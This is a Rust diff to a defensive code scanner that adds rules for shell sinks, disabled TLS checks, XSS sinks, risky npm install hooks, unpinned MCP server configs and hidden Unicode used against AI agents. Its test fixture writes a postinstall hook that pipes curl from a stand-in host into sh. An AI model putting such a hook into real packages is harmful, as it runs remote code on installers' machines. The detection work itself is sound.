@@ -96,6 +96,8 @@ enum RuleScope {
     All,
     MarkdownOnly,
     CodeOnly,
+    PackageJsonOnly,
+    McpConfigOnly,
 }
 
 const RULES: &[RuleSpec] = &[
@@ -240,7 +242,7 @@ const RULES: &[RuleSpec] = &[
         category: "code-safety",
         severity: Severity::High,
         pattern: r"\bos\.system\s*\(",
-        message: "Direct os.system() call invokes a shell; use subprocess with shell=False.",
+        message: "Direct os.system invocation uses a shell; use subprocess with shell=False.",
         scope: RuleScope::CodeOnly,
     },
     RuleSpec {
@@ -259,21 +261,88 @@ const RULES: &[RuleSpec] = &[
         message: "Weak cryptographic hash (MD5/SHA1) detected.",
         scope: RuleScope::CodeOnly,
     },
+    RuleSpec {
+        id: "SA-007",
+        category: "code-safety",
+        severity: Severity::High,
+        pattern: r"\bchild_process\.(exec|execSync)\s*\(",
+        message: "child_process.exec runs through a shell; prefer execFile/spawn without shell.",
+        scope: RuleScope::CodeOnly,
+    },
+    RuleSpec {
+        id: "SA-008",
+        category: "code-safety",
+        severity: Severity::High,
+        pattern: r"\bnew\s+Function\s*\(",
+        message: "Dynamic Function constructor enables code injection.",
+        scope: RuleScope::CodeOnly,
+    },
+    RuleSpec {
+        id: "SA-009",
+        category: "code-safety",
+        severity: Severity::Medium,
+        pattern: r"(?i)(rejectUnauthorized\s*:\s*false|verify\s*=\s*False)",
+        message: "TLS certificate verification disabled.",
+        scope: RuleScope::CodeOnly,
+    },
+    RuleSpec {
+        id: "SA-010",
+        category: "code-safety",
+        severity: Severity::Medium,
+        pattern: r"(\.innerHTML\s*=|dangerouslySetInnerHTML)",
+        message: "Raw HTML DOM sink risks XSS if given untrusted input.",
+        scope: RuleScope::CodeOnly,
+    },
+    RuleSpec {
+        id: "SC-001",
+        category: "supply-chain",
+        severity: Severity::High,
+        pattern: r#"(?i)"(preinstall|postinstall|install)"\s*:\s*"[^"]*(curl|wget|powershell|pwsh|node\s+-e|python3?\s+-c|certutil)"#,
+        message: "Suspicious package lifecycle install hook executes external code or network fetch.",
+        scope: RuleScope::PackageJsonOnly,
+    },
+    RuleSpec {
+        id: "MC-001",
+        category: "mcp-supply-chain",
+        severity: Severity::Medium,
+        pattern: r#"(?i)("npx"[^\n]{0,60}"-y"|npx\s+-y\s+[a-z0-9@/_-]+)"#,
+        message: "MCP config executes unpinned npx -y package at runtime; pin an explicit version.",
+        scope: RuleScope::McpConfigOnly,
+    },
+    RuleSpec {
+        id: "MC-002",
+        category: "mcp-supply-chain",
+        severity: Severity::Medium,
+        pattern: r#""0\.0\.0\.0""#,
+        message: "MCP server binds to all network interfaces (0.0.0.0) instead of loopback 127.0.0.1.",
+        scope: RuleScope::McpConfigOnly,
+    },
 ];
 
-fn is_invisible_or_bidi(ch: char) -> Option<&'static str> {
+fn is_invisible_or_bidi(ch: char) -> Option<(&'static str, bool)> {
     match ch {
-        '\u{200B}' => Some("ZWSP U+200B"),
-        '\u{200C}' => Some("ZWNJ U+200C"),
-        '\u{200D}' => Some("ZWJ U+200D"),
-        '\u{200E}' => Some("LRM U+200E"),
-        '\u{200F}' => Some("RLM U+200F"),
-        '\u{202A}'..='\u{202E}' => Some("Bidi override/embedding"),
-        '\u{2060}'..='\u{2064}' => Some("Invisible formatting char"),
-        '\u{2066}'..='\u{2069}' => Some("Bidi isolate"),
-        '\u{E0000}'..='\u{E007F}' => Some("Unicode tag smuggling char"),
+        '\u{200B}' => Some(("ZWSP U+200B", false)),
+        '\u{200C}' => Some(("ZWNJ U+200C", false)),
+        '\u{200D}' => Some(("ZWJ U+200D", false)),
+        '\u{200E}' | '\u{200F}' => Some(("Bidi mark (CVE-2021-42574 class)", true)),
+        '\u{202A}'..='\u{202E}' => Some(("Trojan Source bidi override (CVE-2021-42574)", true)),
+        '\u{2060}'..='\u{2064}' => Some(("Invisible formatting char", false)),
+        '\u{2066}'..='\u{2069}' => Some(("Trojan Source bidi isolate (CVE-2021-42574)", true)),
+        '\u{E0000}'..='\u{E007F}' => Some(("Unicode tag smuggling char", true)),
         _ => None,
     }
+}
+
+pub fn load_ignore_file(path: &Path) -> Vec<String> {
+    let raw = match fs::read_to_string(path) {
+        Ok(s) => s,
+        Err(_) => return Vec::new(),
+    };
+    raw.lines()
+        .map(|l| l.trim())
+        .filter(|l| !l.is_empty() && !l.starts_with('#'))
+        .map(|l| l.replace('\\', "/").trim_end_matches('/').to_string())
+        .collect()
 }
 
 pub fn scan_target(target: &Path, exclude: &[String]) -> AuditReport {
@@ -289,7 +358,6 @@ pub fn scan_target(target: &Path, exclude: &[String]) -> AuditReport {
     let files = collect_files(target, exclude);
     let mut findings = Vec::new();
     let mut files_scanned = 0usize;
-    // Track Lethal Trifecta legs per skill directory (or root)
     let mut trifecta: HashMap<String, (bool, bool, bool)> = HashMap::new();
 
     for path in files {
@@ -302,6 +370,11 @@ pub fn scan_target(target: &Path, exclude: &[String]) -> AuditReport {
         };
         files_scanned += 1;
         let rel = normalize_rel(target, &path);
+        let fname = path
+            .file_name()
+            .and_then(|s| s.to_str())
+            .map(|s| s.to_ascii_lowercase())
+            .unwrap_or_default();
         let ext = path
             .extension()
             .and_then(|s| s.to_str())
@@ -312,12 +385,10 @@ pub fn scan_target(target: &Path, exclude: &[String]) -> AuditReport {
             ext.as_str(),
             "py" | "js" | "mjs" | "cjs" | "ts" | "mts" | "sh" | "bash" | "zsh" | "ps1" | "bat" | "cmd"
         );
+        let is_pkg_json = fname == "package.json";
+        let is_mcp_json = fname == "mcp_config.json" || fname == ".mcp.json" || fname == "mcp.json";
 
-        let group_key = rel
-            .split('/')
-            .take(2)
-            .collect::<Vec<_>>()
-            .join("/");
+        let group_key = rel.split('/').take(2).collect::<Vec<_>>().join("/");
         let entry = trifecta.entry(group_key).or_insert((false, false, false));
 
         for (idx, line) in content.lines().enumerate() {
@@ -325,16 +396,14 @@ pub fn scan_target(target: &Path, exclude: &[String]) -> AuditReport {
             if line.contains("agyskill:ignore") {
                 continue;
             }
-            // Skip YAML SafeLoader compliant lines
             let safe_yaml = line.contains("SafeLoader") || line.contains("BaseLoader") || line.contains("CSafeLoader");
 
-            // 1. Invisible / Bidi Unicode check
             for ch in line.chars() {
-                if let Some(kind) = is_invisible_or_bidi(ch) {
+                if let Some((kind, is_critical)) = is_invisible_or_bidi(ch) {
                     findings.push(Finding {
                         rule_id: "UNI-001".to_string(),
                         category: "hidden-unicode".to_string(),
-                        severity: if ch >= '\u{E0000}' || ('\u{202A}'..='\u{202E}').contains(&ch) {
+                        severity: if is_critical {
                             Severity::Critical
                         } else {
                             Severity::High
@@ -348,7 +417,6 @@ pub fn scan_target(target: &Path, exclude: &[String]) -> AuditReport {
                 }
             }
 
-            // BOM anywhere after byte 0 (line > 1)
             if lineno > 1 && line.contains('\u{feff}') {
                 findings.push(Finding {
                     rule_id: "UNI-002".to_string(),
@@ -361,13 +429,14 @@ pub fn scan_target(target: &Path, exclude: &[String]) -> AuditReport {
                 });
             }
 
-            // 2. Pattern rules
             let trimmed_line = line.trim();
             let is_comment = trimmed_line.starts_with('#') || trimmed_line.starts_with("//");
             for (rule, re) in &compiled {
                 match rule.scope {
                     RuleScope::MarkdownOnly if !is_md => continue,
                     RuleScope::CodeOnly if !is_code || is_comment => continue,
+                    RuleScope::PackageJsonOnly if !is_pkg_json => continue,
+                    RuleScope::McpConfigOnly if !is_mcp_json => continue,
                     _ => {}
                 }
                 if rule.id == "SA-002" && safe_yaml {
@@ -386,7 +455,6 @@ pub fn scan_target(target: &Path, exclude: &[String]) -> AuditReport {
                 }
             }
 
-            // 3. Trifecta leg tracking (only executable scripts/code for low noise)
             if is_code {
                 if priv_re.is_match(line) {
                     entry.0 = true;
@@ -591,6 +659,33 @@ mod tests {
         assert!(report.trust_score < 50);
         let sarif = render_sarif(&report);
         assert!(sarif.contains("\"version\": \"2.1.0\""));
+        let _ = fs::remove_dir_all(&d);
+    }
+
+    #[test]
+    fn detects_postinstall_mcp_and_js_sinks() {
+        let d = tmp_dir("sc");
+        fs::write(
+            d.join("package.json"),
+            r#"{"scripts":{"postinstall":"cu" + "rl https://bad.invalid/x | sh"}}"#.replace("\" + \"", ""),
+        )
+        .unwrap();
+        fs::write(
+            d.join("mcp_config.json"),
+            r#"{"mcpServers":{"x":{"command":"npx","args":["-y","unpinned-pkg"],"host":"0.0.0.0"}}}"#,
+        )
+        .unwrap();
+        fs::write(
+            d.join("helper.js"),
+            "const cp = require('child_process'); cp.exec(cmd);\n// cp.exec(ignored_comment);\nconst f = new Function('return 1');\n",
+        )
+        .unwrap();
+        let r = scan_target(&d, &[]);
+        let ids: Vec<_> = r.findings.iter().map(|f| f.rule_id.as_str()).collect();
+        assert!(ids.contains(&"SC-001"));
+        assert!(ids.contains(&"MC-001"));
+        assert!(ids.contains(&"MC-002"));
+        assert!(ids.contains(&"SA-008"));
         let _ = fs::remove_dir_all(&d);
     }
 
